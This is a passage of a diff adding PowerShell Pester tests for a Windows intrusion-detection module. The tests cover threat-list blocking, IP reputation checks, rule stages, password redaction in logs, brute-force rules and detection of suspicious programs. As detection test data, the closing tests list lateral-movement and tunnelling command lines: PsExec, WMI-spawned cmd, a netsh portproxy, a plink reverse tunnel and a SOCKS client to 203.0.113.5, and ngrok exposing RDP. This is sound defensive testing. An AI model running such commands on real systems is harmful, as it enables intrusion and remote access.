@@ -376,7 +376,7 @@ Describe 'Set-MDBlockingConfig' {
         $st.ListasAmeacas.SpamhausAtivo | Should -BeFalse
         $st.ListasAmeacas.FontesPersonalizadas[0].Url | Should -Be 'https://x.com/ips.txt'
         $st.ListasAmeacas.IntervaloPersonalizadasHoras | Should -Be 2
-        $st.ListasAmeacas.Fontes[0].Personalizada | Should -BeTrue
+        $st.ListasAmeacas.Fontes[-1].Personalizada | Should -BeTrue
         (Import-MDPolicy).BruteForce.DuracaoBloqueioHoras | Should -Be 0
         (Import-MDPolicy).BruteForce.LimiteFalhas | Should -Be 10
         Should -Invoke -ModuleName MaisDetect.Protect Start-ScheduledTask -Times 1
@@ -927,5 +927,467 @@ Describe 'Vigia de mineração inteligente' {
     It 'política antiga com 70% passa para 30%' {
         $a = Join-Path $script:d 'p.json'; Set-Content $a '{"ClientId":"t","Mineracao":{"Ativo":true,"CpuLimite":70}}'
         (Import-MDPolicy -Path $a).Mineracao.CpuLimite | Should -Be 30
+    }
+}
+
+Describe 'Listas prontas e reputação' {
+    BeforeEach {
+        $env:MAISDETECT_HOME = Join-Path $TestDrive ([guid]::NewGuid())
+        Mock -ModuleName MaisDetect.Protect New-NetFirewallRule { }
+        Mock -ModuleName MaisDetect.Protect Set-NetFirewallRule { }
+        Mock -ModuleName MaisDetect.Protect Get-NetFirewallRule { }
+        Mock -ModuleName MaisDetect.Protect Remove-NetFirewallRule { }
+        Mock -ModuleName MaisDetect.Protect Write-EventLog { }
+        Mock -ModuleName MaisDetect.Protect New-EventLog { }
+        Mock -ModuleName MaisDetect.Protect Start-ScheduledTask { }
+        Mock -ModuleName MaisDetect.Protect Get-ScheduledTask { }
+        Mock -ModuleName MaisDetect.Protect Invoke-WebRequest { [pscustomobject]@{ Content = "# minha`r`n45.198.224.9/24 # x`n8.8.4.4;`n10.0.0.0/8`nlixo`n999.1.1.1`n2a00:1::5/32`n" } }
+        $script:pol = InModuleScope MaisDetect.Protect { Get-MDDefaultPolicy }
+        $pol.ListasAmeacas.Fontes = @('atacantes-mais-dados')
+    }
+    It 'política antiga ganha as listas novas e mantém desligada a que o usuário desligou' {
+        $a = Join-Path $TestDrive 'antiga.json'
+        '{"ClientId":"c1","ListasAmeacas":{"Ativo":true,"Fontes":[],"FontesPersonalizadas":[]}}' | Set-Content $a
+        (Import-MDPolicy -Path $a).ListasAmeacas.Fontes | Should -Be @('atacantes-mais-dados', 'abuseipdb', 'ipsum')
+        '{"ClientId":"c1","ListasAmeacas":{"Ativo":true,"CatalogoVersao":2,"Fontes":["ipsum"],"FontesPersonalizadas":[]}}' | Set-Content $a
+        (Import-MDPolicy -Path $a).ListasAmeacas.Fontes | Should -Be @('ipsum')
+    }
+    It 'lista pequena vira regra só de entrada, com redes corrigidas e sem rede local' {
+        $st = Update-MDThreatList -Policy $pol -Confirm:$false
+        Should -Invoke -ModuleName MaisDetect.Protect New-NetFirewallRule -Times 1 -Exactly -ParameterFilter { $Direction -eq 'Inbound' -and (@($RemoteAddress) -join ' ') -eq '45.198.224.0/24 8.8.4.4 2a00:1::/32' }
+        $st.Fontes[0].Modo | Should -Be 'Firewall'
+        $st.Fontes[0].Ignoradas | Should -Be 3
+    }
+    It 'lista grande não vai para o firewall e bloqueia na primeira tentativa' {
+        InModuleScope MaisDetect.Protect -Parameters @{ pol = $pol } {
+            param($pol)
+            $antes = $script:MDThreatFirewallMax
+            $script:MDThreatFirewallMax = 2
+            try { $st = Update-MDThreatList -Policy $pol -Confirm:$false } finally { $script:MDThreatFirewallMax = $antes }
+            $st.Fontes[0].Modo | Should -Be 'Tentativa'
+            Should -Invoke New-NetFirewallRule -Times 0
+            $ix = Import-MDThreatIndex -Policy $pol
+            Find-MDThreatList -Indice $ix -Ip '45.198.224.200' | Should -BeLike '*Mais Dados'
+            Find-MDThreatList -Indice $ix -Ip '2a00:1::99' | Should -BeLike '*Mais Dados'
+            Find-MDThreatList -Indice $ix -Ip '45.198.225.1' | Should -BeNullOrEmpty
+            Find-MDThreatList -Indice $ix -Ip '10.1.1.1' | Should -BeNullOrEmpty
+            $est = @{ Bloqueados = @{}; Avisados = @{} }
+            $f = [pscustomobject]@{ Ip = '45.198.224.200'; Fonte = 'RDP conexão (131)' }
+            (Test-MDThreatAttempt -Falha $f -Indice $ix -Estado $est).DeLista | Should -BeTrue
+        }
+    }
+    It 'IP liberado depois sai da regra sem baixar a lista de novo' {
+        Update-MDThreatList -Policy $pol -Confirm:$false | Out-Null
+        $pol.Allowlist = @($pol.Allowlist) + '45.198.224.7'
+        Update-MDThreatList -Policy $pol -Confirm:$false | Out-Null
+        Should -Invoke -ModuleName MaisDetect.Protect Invoke-WebRequest -Times 1 -Exactly
+        Should -Invoke -ModuleName MaisDetect.Protect New-NetFirewallRule -Times 1 -Exactly -ParameterFilter { @($RemoteAddress) -notcontains '45.198.224.0/24' }
+    }
+    It 'painel escolhe as listas prontas, troca endereço do GitHub e nunca mostra a chave' {
+        $st = Set-MDBlockingConfig -ListasProntas 'ipsum', 'redes-sequestradas' -AbuseIPDBChave ('a' * 76 + 'wxyz') -VirusTotalAtivo $false -FontesPersonalizadas @(@{ Nome = 'n'; Url = 'https://github.com/a/b/blob/main/x.txt' }) -Confirm:$false
+        (Import-MDPolicy).ListasAmeacas.Fontes | Should -Be @('ipsum', 'spamhaus-drop-v4', 'spamhaus-drop-v6')
+        $st.ListasAmeacas.FontesPersonalizadas[0].Url | Should -Be 'https://raw.githubusercontent.com/a/b/main/x.txt'
+        $r = $st.ListasAmeacas.Reputacao
+        $r[0].ChaveFinal | Should -Be 'wxyz'
+        $r[1].Ativo | Should -BeFalse
+        ($st | ConvertTo-Json -Depth 8) | Should -Not -BeLike '*aaaaaaaa*'
+        { Set-MDBlockingConfig -FontesPersonalizadas @(@{ Nome = 'ipsum'; Url = 'https://x.com/1' }) -Confirm:$false } | Should -Throw '*reservado*'
+        { Set-MDBlockingConfig -VirusTotalChave 'curta' -Confirm:$false } | Should -Throw '*inválida*'
+        (Set-MDBlockingConfig -ListasProntas @() -Confirm:$false).ListasAmeacas.Catalogo.Ativa | Should -Not -Contain $true
+    }
+    It 'reputação: nota ruim bloqueia, guarda a resposta e não consulta rede local' {
+        InModuleScope MaisDetect.Protect -Parameters @{ pol = $pol } {
+            param($pol)
+            $pol.Reputacao.AbuseIPDBChave = 'x' * 80; $pol.Reputacao.VirusTotalChave = 'y' * 64
+            $global:MDPedidos = 0; $global:MDCodigo = 200
+            Mock Start-MDReputationRequest {
+                $global:MDPedidos++
+                $r = New-Object System.Net.Http.HttpResponseMessage([System.Net.HttpStatusCode]$global:MDCodigo)
+                $txt = '{"data":{"abuseConfidenceScore":10,"totalReports":1,"isWhitelisted":false}}'
+                if ($Servico -eq 'VirusTotal') { $txt = '{"data":{"attributes":{"last_analysis_stats":{"malicious":9}}}}' }
+                $r.Content = New-Object System.Net.Http.StringContent($txt)
+                [System.Threading.Tasks.Task]::FromResult($r)
+            }
+            $e = New-MDReputationState
+            Add-MDReputationQuery -Estado $e -Ip '192.168.1.5' -Policy $pol | Out-Null
+            Step-MDReputation -Estado $e -Policy $pol | Out-Null
+            $global:MDPedidos | Should -Be 0
+            Add-MDReputationQuery -Estado $e -Ip '45.1.1.1' -Policy $pol | Should -BeNullOrEmpty
+            $ruins = @(1..4 | ForEach-Object { Step-MDReputation -Estado $e -Policy $pol })
+            $ruins.Count | Should -Be 1
+            $ruins[0].Motivo | Should -BeLike 'VirusTotal: 9*'
+            Save-MDReputationState $e
+            Add-MDReputationQuery -Estado (New-MDReputationState) -Ip '45.1.1.1' -Policy $pol | Should -BeLike 'VirusTotal*'
+            $global:MDCodigo = 429
+            $e.Canais.AbuseIPDB.ProximaEm = [datetime]::MinValue
+            Add-MDReputationQuery -Estado $e -Ip '45.1.1.2' -Policy $pol | Out-Null
+            1..3 | ForEach-Object { Step-MDReputation -Estado $e -Policy $pol } | Out-Null
+            $e.Canais.AbuseIPDB.Erro | Should -BeLike 'Limite*'
+            $e.Canais.AbuseIPDB.PausaAte | Should -BeGreaterThan (Get-Date)
+        }
+    }
+}
+
+Describe 'Regras: estágios' {
+    BeforeEach { $env:MAISDETECT_HOME = Join-Path $TestDrive ([guid]::NewGuid()); New-Item -ItemType Directory $env:MAISDETECT_HOME | Out-Null }
+
+    It 'tem 31 regras numeradas em ordem e só 9, 10, 12, 17, 18 e 19 vêm em Observar' {
+        $r = @(Get-MDRule)
+        ($r.Id -join ',') | Should -Be ((1..31) -join ',')
+        (@($r | Where-Object Estagio -eq 'Observar').Id -join ',') | Should -Be '9,10,12,17,18,19'
+        @($r | Where-Object Estagio -eq 'Desligado').Count | Should -Be 0
+    }
+    It 'política antiga, sem Regras, usa o padrão' {
+        Get-MDRuleStage -Id 1 -Policy ([pscustomobject]@{ ClientId = 'x' }) | Should -Be 'Ativado'
+        Get-MDRuleStage -Id 12 -Policy ([pscustomobject]@{ ClientId = 'x' }) | Should -Be 'Observar'
+    }
+    It 'muda, grava na política e registra nos Logs' {
+        '{ "ClientId": "x" }' | Set-Content (Join-Path $env:MAISDETECT_HOME 'policy.json')
+        $m = @(Set-MDRule -Estagios @{ 12 = 'Ativado'; 7 = 'Desligado' } -Usuario 'painel' -Confirm:$false)
+        $m.Count | Should -Be 2
+        Get-MDRuleStage -Id 12 -Policy (Import-MDPolicy) | Should -Be 'Ativado'
+        Get-MDRuleStage -Id 7 -Policy (Import-MDPolicy) | Should -Be 'Desligado'
+        $l = Get-MDRegistro -Tipo 'Configuração'
+        $l.Total | Should -Be 2
+        ($l.Itens.Mensagem -join '|') | Should -Match 'Regra 7 \(WMI\) mudou de Ativado para Desligado'
+        @(Get-MDRule | Where-Object Id -eq 7)[0].Em30Dias | Should -Be 0
+    }
+    It 'recusa regra, estágio e máquina essencial inválidos' {
+        { Set-MDRule -Estagios @{ 99 = 'Ativado' } -Confirm:$false } | Should -Throw
+        { Set-MDRule -Estagios @{ 1 = 'Talvez' } -Confirm:$false } | Should -Throw
+        { Set-MDRule -Essenciais 'abc' -Confirm:$false } | Should -Throw
+        { Set-MDRule -Essenciais '10.0.0.0/8' -Confirm:$false } | Should -Throw
+    }
+    It 'só pede senha para baixar a proteção' {
+        Test-MDRuleLowering -Estagios @{ 12 = 'Ativado' } | Should -BeFalse
+        Test-MDRuleLowering -Estagios @{ 1 = 'Observar' } | Should -BeTrue
+        Test-MDRuleLowering -Essenciais '192.168.0.5' | Should -BeTrue
+        Test-MDRuleLowering -Essenciais @() | Should -BeFalse
+    }
+}
+
+Describe 'Logs' {
+    BeforeEach { $env:MAISDETECT_HOME = Join-Path $TestDrive ([guid]::NewGuid()); New-Item -ItemType Directory $env:MAISDETECT_HOME | Out-Null }
+
+    It 'grava, filtra e conta por regra' {
+        Write-MDRegistro -Tipo 'Regra' -Regra 6 -Gravidade 'Alerta' -Mensagem 'PsExec em C:\Temp "x"' -Origem '192.168.0.9'
+        Write-MDRegistro -Tipo 'Regra' -Regra 16 -Gravidade 'Critico' -Mensagem 'Ação com acento'
+        Write-MDRegistro -Tipo 'Teste' -Regra 16 -Mensagem 'teste'
+        (Get-MDRegistro).Total | Should -Be 3
+        (Get-MDRegistro -Regra 6).Itens[0].Mensagem | Should -Be 'PsExec em C:\Temp "x"'
+        (Get-MDRegistro -Gravidade 'Critico').Itens[0].Mensagem | Should -Be 'Ação com acento'
+        (Get-MDRegistro -Texto 'c:\temp').Total | Should -Be 1
+        (Get-MDRegistro -Texto '192.168.0.9').Total | Should -Be 1
+        (Get-MDRegistro -Pular 1 -Quantos 1).Itens.Count | Should -Be 1
+        @(Get-MDRule | Where-Object Id -eq 16)[0].Em30Dias | Should -Be 1
+    }
+    It 'apaga só o que passou de 90 dias' {
+        Write-MDRegistro -Tipo 'Regra' -Mensagem 'hoje'
+        $p = Join-Path $env:MAISDETECT_HOME 'registros'
+        foreach ($d in 95, 80) { '{}' | Set-Content (Join-Path $p ((Get-Date).AddDays(-$d).ToString('yyyy-MM-dd') + '.jsonl')) }
+        InModuleScope MaisDetect.Protect { Clear-MDRegistro }
+        @(Get-ChildItem $p -Filter *.jsonl).Count | Should -Be 2
+    }
+    It 'esconde a senha: <L>' -ForEach @(
+        @{ L = 'net user joao Segredo99 /add' }, @{ L = 'net use Z: \\srv\c$ Segredo99 /user:adm' }, @{ L = 'psexec \\srv -u adm -p Segredo99 cmd' }
+        @{ L = 'app.exe --password=Segredo99' }, @{ L = 'app.exe /senha:Segredo99' }, @{ L = 'curl ftp://adm:Segredo99@host/x' }, @{ L = 'wmic /node:x /user:a /password:"Segredo99 b"' }
+    ) { Hide-MDSecret $L | Should -Not -Match 'Segredo99' }
+    It 'não estraga texto comum: <L>' -ForEach @(
+        @{ L = 'ssh -p 2222 host' }, @{ L = 'errou a senha de 5 contas diferentes' }, @{ L = 'net user joao /delete' }, @{ L = "errou a senha 12 vezes na conta 'joao'" }
+    ) { Hide-MDSecret $L | Should -Be $L }
+    It 'o alerta também vai para os Logs' {
+        InModuleScope MaisDetect.Protect { Write-MDAlert -Tipo 'ForcaBruta' -Regra 21 -Acao 'Bloqueou' -Origem '203.0.113.9' -Mensagem 'IP 203.0.113.9 bloqueado' | Out-Null }
+        $i = (Get-MDRegistro -Regra 21).Itens[0]
+        $i.Tipo | Should -Be 'Força bruta'; $i.Acao | Should -Be 'Bloqueou'; $i.Origem | Should -Be '203.0.113.9'
+    }
+}
+
+Describe 'Máquina interna atacando (regras 1 a 5)' {
+    BeforeEach {
+        $env:MAISDETECT_HOME = Join-Path $TestDrive ([guid]::NewGuid()); New-Item -ItemType Directory $env:MAISDETECT_HOME | Out-Null
+        InModuleScope MaisDetect.Protect {
+            $script:Pol = Get-MDDefaultPolicy; $script:Pol.Allowlist = @('192.168.0.0/24')
+            $script:MDEssCache = @(); $script:MDEssEm = Get-Date
+            $script:Est = New-MDRuleState; $script:Est.HistoricoPronto = $true; $script:Est.Locais = @('192.168.0.1')
+            function script:Falha([string]$U, [string]$Cod = '0xc000006a', [string]$Ip = '192.168.0.50', [string]$Fonte = 'Logon do Windows (4625)') {
+                Test-MDInternalFailure -Estado $script:Est -Policy $script:Pol -Falha ([pscustomobject]@{ Ip = $Ip; Usuario = $U; Quando = (Get-Date); Fonte = $Fonte; Codigo = $Cod })
+            }
+            function script:Dec([string]$Ip) { [pscustomobject]@{ Ip = $Ip; Regra = 1; Bloquear = $true; Chave = $Ip; Motivo = 'teste' } }
+            function script:Bloq([string]$Ip) { Invoke-MDInternalBlock -Decisao (Dec $Ip) -Policy $script:Pol -Estado $script:Est }
+            Mock Sync-MDIpBlockRules { }
+        }
+    }
+    It 'regra 1: 5 contas diferentes, não 4' {
+        InModuleScope MaisDetect.Protect {
+            foreach ($i in 1..4) { Falha "u$i" | Should -BeNullOrEmpty }
+            (Falha 'EMP\U4') | Should -BeNullOrEmpty
+            $d = Falha 'u5@emp.local'; $d.Regra | Should -Be 1; $d.Bloquear | Should -BeTrue
+        }
+    }
+    It 'regra 1: computador de uso comum, com contas conhecidas, não dispara' {
+        InModuleScope MaisDetect.Protect {
+            foreach ($i in 1..6) { Add-MDKnownLogon -Estado $script:Est -Ip '192.168.0.50' -Usuario "u$i" }
+            foreach ($i in 1..6) { Falha "u$i" | Should -BeNullOrEmpty }
+        }
+    }
+    It 'regra 2: 3 contas que não existem' {
+        InModuleScope MaisDetect.Protect {
+            Falha 'a' '0xc0000064' | Should -BeNullOrEmpty; Falha 'b' '0xc0000064' | Should -BeNullOrEmpty
+            (Falha 'c' '0xc0000064').Regra | Should -Be 2
+        }
+    }
+    It 'regra 3 na conta nunca usada; regra 4 na conhecida, que só bloqueia com 100 erros' {
+        InModuleScope MaisDetect.Protect {
+            foreach ($i in 1..9) { Falha 'adm' | Should -BeNullOrEmpty }
+            (Falha 'adm').Regra | Should -Be 3
+            Add-MDKnownLogon -Estado $script:Est -Ip '192.168.0.60' -Usuario 'EMP\maria'
+            foreach ($i in 1..9) { Falha 'maria' -Ip '192.168.0.60' | Should -BeNullOrEmpty }
+            foreach ($i in 10..99) { $d = Falha 'maria' -Ip '192.168.0.60' }
+            $d.Regra | Should -Be 4; $d.Bloquear | Should -BeFalse
+            (Falha 'maria' -Ip '192.168.0.60').Bloquear | Should -BeTrue
+        }
+    }
+    It 'sem o histórico pronto, a regra 3 não bloqueia' {
+        InModuleScope MaisDetect.Protect { $script:Est.HistoricoPronto = $false; foreach ($i in 1..10) { $d = Falha 'adm' }; $d.Regra | Should -Be 4; $d.Bloquear | Should -BeFalse }
+    }
+    It 'a mesma tentativa em dois logs conta uma vez; senha vencida e conta de computador não contam' {
+        InModuleScope MaisDetect.Protect {
+            foreach ($i in 1..9) { Falha 'adm' | Should -BeNullOrEmpty; Falha 'adm' -Fonte 'Kerberos (4771)' -Cod '' | Should -BeNullOrEmpty }
+            foreach ($i in 1..30) { Falha "v$i" '0xc0000071' -Ip '192.168.0.70' | Should -BeNullOrEmpty; Falha "PC$i$" -Ip '192.168.0.71' | Should -BeNullOrEmpty }
+        }
+    }
+    It 'bloqueia só a máquina, por 1 hora, mesmo na rede liberada; se insistir, 24 horas' {
+        InModuleScope MaisDetect.Protect {
+            Bloq '192.168.0.50' | Should -Be 'Bloqueou'
+            $a = @(Get-MDAction); $a.Count | Should -Be 1; $a[0].Alvo | Should -Be '192.168.0.50'
+            (([datetime]$a[0].ExpiraEm) - (Get-Date)).TotalMinutes | Should -BeLessThan 61
+            Set-MDActionStatus -Ids @([string]$a[0].Id) -Status 'Desfeita'
+            $script:Est.Avisos.Clear()
+            Bloq '192.168.0.50' | Should -Be 'Bloqueou'
+            (([datetime]@(Get-MDAction)[0].ExpiraEm) - (Get-Date)).TotalHours | Should -BeGreaterThan 23
+            (Get-MDRegistro -Regra 1).Itens[0].Acao | Should -Be 'Bloqueou'
+        }
+    }
+    It 'não bloqueia essencial, em Observar, pausado, nem a 4ª máquina em 1 hora' {
+        InModuleScope MaisDetect.Protect {
+            $script:Pol.Regras.Essenciais = @('192.168.0.51')
+            Bloq '192.168.0.51' | Should -Be 'Aguarda decisão'
+            Bloq '192.168.0.1' | Should -Be 'Avisou'
+            foreach ($i in 1..10) { Add-MDKnownLogon -Estado $script:Est -Ip '192.168.0.52' -Usuario "w$i" }
+            Bloq '192.168.0.52' | Should -Be 'Aguarda decisão'
+            $script:Pol.Regras.Estagios = [pscustomobject]@{ '1' = 'Observar' }
+            Bloq '192.168.0.53' | Should -Be 'Só observou'
+            $script:Pol.Regras.Estagios = [pscustomobject]@{ '1' = 'Desligado' }
+            Bloq '192.168.0.54' | Should -Be ''
+            $script:Pol.Regras.Estagios = [pscustomobject]@{}; $script:Pol.BloqueioPausado = $true
+            Bloq '192.168.0.55' | Should -Be 'Aguarda decisão'
+            $script:Pol.BloqueioPausado = $false
+            @(Get-MDAction).Count | Should -Be 0
+            foreach ($i in 61..63) { Bloq "192.168.0.$i" | Should -Be 'Bloqueou' }
+            Bloq '192.168.0.64' | Should -Be 'Aguarda decisão'
+            @(Get-MDAction).Count | Should -Be 3
+        }
+    }
+    It 'regra 5: dois tipos diferentes sim; PsExec + WMI não; regra em Observar não conta' {
+        InModuleScope MaisDetect.Protect {
+            $par = @{ Policy = $script:Pol; Estado = $script:Est; Texto = 'x'; Origem = '192.168.0.80' }
+            [void](Invoke-MDRuleHit -Regra 6 @par); [void](Invoke-MDRuleHit -Regra 7 @par)
+            @(Get-MDAction).Count | Should -Be 0
+            [void](Invoke-MDRuleHit -Regra 12 @par)
+            @(Get-MDAction).Count | Should -Be 0
+            [void](Invoke-MDRuleHit -Regra 15 @par)
+            @(Get-MDAction).Count | Should -Be 1
+            (Get-MDRegistro -Regra 5).Itens[0].Acao | Should -Be 'Bloqueou'
+        }
+    }
+    It 'caminho completo: máquina liberada testando contas é bloqueada; IP de fora segue a força bruta' {
+        InModuleScope MaisDetect.Protect {
+            $cont = @{ FalhasLogin = 0; IpsBloqueados = 0 }
+            $script:Pol.Reputacao.AbuseIPDBAtivo = $false; $script:Pol.Reputacao.VirusTotalAtivo = $false
+            $par = @{ Policy = $script:Pol; Regras = $script:Est; ForcaBruta = (New-MDBruteForceState); Reputacao = (New-MDReputationState); Contadores = $cont }
+            foreach ($i in 1..5) { [void](Invoke-MDLoginRule @par -Falha ([pscustomobject]@{ Ip = '192.168.0.90'; Usuario = "z$i"; Quando = (Get-Date); Fonte = 'Logon do Windows (4625)'; Codigo = ''; Inexistente = $false })) }
+            foreach ($i in 1..2) { [void](Invoke-MDLoginRule @par -Falha ([pscustomobject]@{ Ip = '203.0.113.7'; Usuario = 'adm'; Quando = (Get-Date); Fonte = 'FTP (FileZilla)'; Codigo = ''; Inexistente = $false })) }
+            (@(Get-MDAction).Alvo | Sort-Object) -join ',' | Should -Be '192.168.0.90,203.0.113.7'
+            (Get-MDRegistro -Regra 21).Total | Should -Be 1
+        }
+    }
+}
+
+Describe 'Força bruta sem IP (regra 20)' {
+    BeforeAll {
+        function EventoSemIp([string]$U = 'Administrador', [string]$Tipo = '3', [string]$Prog = '-', [string]$Ip = '-', [string]$Sub = '0xc000006a') {
+            "<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><EventID>4625</EventID><TimeCreated SystemTime='$((Get-Date).ToUniversalTime().ToString('o'))'/></System><EventData><Data Name='TargetUserName'>$U</Data><Data Name='Status'>0xc000006d</Data><Data Name='SubStatus'>$Sub</Data><Data Name='LogonType'>$Tipo</Data><Data Name='WorkstationName'>KALI</Data><Data Name='ProcessName'>$Prog</Data><Data Name='IpAddress'>$Ip</Data></EventData></Event>"
+        }
+    }
+    BeforeEach {
+        $env:MAISDETECT_HOME = Join-Path $TestDrive ([guid]::NewGuid()); New-Item -ItemType Directory $env:MAISDETECT_HOME | Out-Null
+        InModuleScope MaisDetect.Protect {
+            $script:Pol = Get-MDDefaultPolicy; $script:Est = New-MDRuleState; $script:Est.HistoricoPronto = $true; $script:Sem = $script:Est.SemIp
+            function script:Sf($Q, $G = 'fora', $P = '') { $script:Sem.Falhas.Add([pscustomobject]@{ Quando = $Q; Conta = 'administrador'; Tipo = '3'; Grupo = $G; Programa = $P; Estacao = 'KALI' }) }
+        }
+    }
+    It 'lê o evento sem IP e separa a origem' {
+        $evs = @((EventoSemIp), (EventoSemIp -Ip '203.0.113.5'), (EventoSemIp -Tipo 5 -Prog 'C:\Windows\System32\services.exe'), (EventoSemIp -Prog 'C:\App\ftp.exe'), (EventoSemIp -Sub '0xc0000071'), (EventoSemIp -Tipo 10 -Prog 'C:\Windows\System32\winlogon.exe'))
+        InModuleScope MaisDetect.Protect -Parameters @{ evs = $evs } {
+            $r = ConvertFrom-MDNoIpFailure $evs[0]; $r.Conta | Should -Be 'administrador'; $r.Grupo | Should -Be 'fora'; [math]::Abs(((Get-Date) - $r.Quando).TotalSeconds) | Should -BeLessThan 5
+            ConvertFrom-MDNoIpFailure $evs[1] | Should -BeNullOrEmpty
+            (ConvertFrom-MDNoIpFailure $evs[2]).Grupo | Should -Be 'servico'
+            (ConvertFrom-MDNoIpFailure $evs[3]).Grupo | Should -Be 'programa'
+            ConvertFrom-MDNoIpFailure $evs[4] | Should -BeNullOrEmpty
+            (ConvertFrom-MDNoIpFailure $evs[5]).Grupo | Should -Be 'fora'
+        }
+    }
+    It 'acha o atacante e deixa em paz quem só está conectado' {
+        InModuleScope MaisDetect.Protect {
+            $t = Get-Date
+            # 50 erros em 10 min (300 por hora), cada um 1 s depois de uma conexão do atacante
+            for ($i = 0; $i -lt 49; $i++) { $q = $t.AddSeconds(-590 + $i * 12); Add-MDRemoteConnection $script:Sem '203.0.113.5' $q.AddSeconds(-1); Sf $q }
+            Add-MDRemoteConnection $script:Sem '198.51.100.7' $t.AddSeconds(-500)
+            foreach ($i in 1..10) { Add-MDRemoteConnection $script:Sem '198.51.100.8' $t.AddSeconds(-600 + $i * 57) }   # monitor batendo a cada minuto
+            $r = @(Step-MDNoIpDecision -SemIp $script:Sem -Estado $script:Est -Policy $script:Pol)
+            $r.Count | Should -Be 1; $r[0].Ip | Should -Be '203.0.113.5'; $r[0].Regra | Should -Be 20
+        }
+    }
+    It 'não bloqueia quem já entrou com senha certa: avisa e espera decisão' {
+        InModuleScope MaisDetect.Protect {
+            Add-MDKnownLogon -Estado $script:Est -Ip '203.0.113.5' -Usuario 'joao'
+            $t = Get-Date
+            for ($i = 0; $i -lt 20; $i++) { $q = $t.AddSeconds(-500 + $i * 20); Add-MDRemoteConnection $script:Sem '203.0.113.5' $q.AddSeconds(-1); Sf $q }
+            @(Step-MDNoIpDecision -SemIp $script:Sem -Estado $script:Est -Policy $script:Pol).Count | Should -Be 0
+            $i = (Get-MDRegistro -Regra 20).Itens[0]; $i.Acao | Should -Be 'Aguarda decisão'; $i.Origem | Should -Be '203.0.113.5'; $i.Mensagem | Should -Match 'KALI'
+        }
+    }
+    It 'conexões ao acaso não viram bloqueio (200 sorteios)' {
+        InModuleScope MaisDetect.Protect {
+            $rnd = New-Object Random 7; $t = Get-Date; $erros = 0
+            for ($k = 0; $k -lt 200; $k++) {
+                $f = @(1..60 | ForEach-Object { $t.AddSeconds(-600 * $rnd.NextDouble()) }); $c = @{ 'x' = (New-Object System.Collections.Generic.List[datetime]) }
+                foreach ($j in 1..15) { $c['x'].Add($t.AddSeconds(-600 * $rnd.NextDouble())) }
+                if (@(Get-MDNoIpSuspect -Falhas $f -Conexoes $c)[0].Certeza) { $erros++ }
+            }
+            $erros | Should -Be 0
+        }
+    }
+    It 'serviço da própria máquina com senha antiga: só avisa, com o nome' {
+        InModuleScope MaisDetect.Protect {
+            foreach ($i in 1..12) { Sf (Get-Date) 'servico' 'C:\Windows\System32\services.exe' }
+            @(Step-MDNoIpDecision -SemIp $script:Sem -Estado $script:Est -Policy $script:Pol).Count | Should -Be 0
+            $i = (Get-MDRegistro -Regra 20).Itens[0]; $i.Acao | Should -Be 'Avisou'; $i.Mensagem | Should -Match 'um serviço do Windows'
+        }
+    }
+    It 'lê a senha recusada nos logs de FTP' {
+        InModuleScope MaisDetect.Protect {
+            (ConvertFrom-MDFtpLine -Tipo FileZilla -Linha '2023-05-01T09:51:55.216Z << [FTP Session 12 203.0.113.9] 530 Login incorrect.').Ip | Should -Be '203.0.113.9'
+            ConvertFrom-MDFtpLine -Tipo FileZilla -Linha '2023-05-01T09:51:55.216Z << [FTP Session 12 203.0.113.9 uk] 230 Login successful.' | Should -BeNullOrEmpty
+            ConvertFrom-MDFtpLine -Tipo FileZilla -Linha '2023-05-01T09:51:55.216Z << [FTP Session 12 203.0.113.9] 530 Please log in with USER and PASS first.' | Should -BeNullOrEmpty
+            (ConvertFrom-MDFtpLine -Tipo FileZilla -Linha '(000012)23/12/2026 10:00:00 - (not logged in) (203.0.113.9)> 530 Login or password incorrect!').Ip | Should -Be '203.0.113.9'
+            $c = 'date time c-ip cs-username s-ip s-port cs-method cs-uri-stem sc-status'.Split(' ')
+            (ConvertFrom-MDFtpLine -Tipo IIS -Campos $c -Linha '2026-12-24 10:00:00 203.0.113.9 adm 10.0.0.1 21 PASS *** 530').Usuario | Should -Be 'adm'
+            ConvertFrom-MDFtpLine -Tipo IIS -Campos $c -Linha '2026-12-24 10:00:00 203.0.113.9 adm 10.0.0.1 21 PASS *** 230' | Should -BeNullOrEmpty
+        }
+    }
+    It 'acompanha o log do FTP só do ponto em que começou, com a conta tentada' {
+        InModuleScope MaisDetect.Protect {
+            $script:ArqFtp = Join-Path $env:MAISDETECT_HOME 'ftp.log'
+            [IO.File]::WriteAllText($script:ArqFtp, "2023-05-01T09:00:00Z << [FTP Session 1 203.0.113.1] 530 Login incorrect.`r`n")
+            Mock Get-MDFtpLogFile { [pscustomobject]@{ Arquivo = $script:ArqFtp; Tipo = 'FileZilla' } }
+            @(Step-MDFtpLog -SemIp $script:Sem).Count | Should -Be 0
+            [IO.File]::AppendAllText($script:ArqFtp, "2023-05-01T09:00:01Z >> [FTP Session 2 203.0.113.2] USER admin`r`n2023-05-01T09:00:02Z << [FTP Session 2 203.0.113.2] 530 Login inc")
+            $script:Sem.ProxFtp = [datetime]::MinValue; @(Step-MDFtpLog -SemIp $script:Sem).Count | Should -Be 0
+            [IO.File]::AppendAllText($script:ArqFtp, "orrect.`r`n"); $script:Sem.ProxFtp = [datetime]::MinValue
+            $r = @(Step-MDFtpLog -SemIp $script:Sem); $r.Count | Should -Be 1; $r[0].Ip | Should -Be '203.0.113.2'; $r[0].Usuario | Should -Be 'admin'
+        }
+    }
+}
+
+Describe 'Regras de programa (6 a 19)' {
+    BeforeEach { $env:MAISDETECT_HOME = Join-Path $TestDrive ([guid]::NewGuid()); New-Item -ItemType Directory $env:MAISDETECT_HOME | Out-Null }
+
+    It 'regra <R>: <L>' -ForEach @(
+        @{ R = 6; N = 'PSEXESVC.exe'; P = 'services.exe'; L = 'C:\Windows\PSEXESVC.exe' }
+        @{ R = 7; N = 'cmd.exe'; P = 'C:\Windows\System32\wbem\WmiPrvSE.exe'; L = 'cmd /c whoami' }
+        @{ R = 8; N = 'wsmprovhost.exe'; P = 'svchost.exe'; L = 'wsmprovhost.exe -Embedding' }
+        @{ R = 11; N = 'netsh.exe'; P = 'cmd.exe'; L = 'netsh interface portproxy add v4tov4 listenport=8080 connectaddress=10.0.0.5 connectport=3389' }
+        @{ R = 12; N = 'plink.exe'; P = 'cmd.exe'; L = 'plink.exe -ssh -N -R 3389:127.0.0.1:3389 root@203.0.113.5' }
+        @{ R = 12; N = 'svc.exe'; P = 'cmd.exe'; L = 'svc.exe client 203.0.113.5:443 R:socks' }
+        @{ R = 12; N = 'ngrok.exe'; P = 'cmd.exe'; L = 'ngrok.exe tcp 3389' }
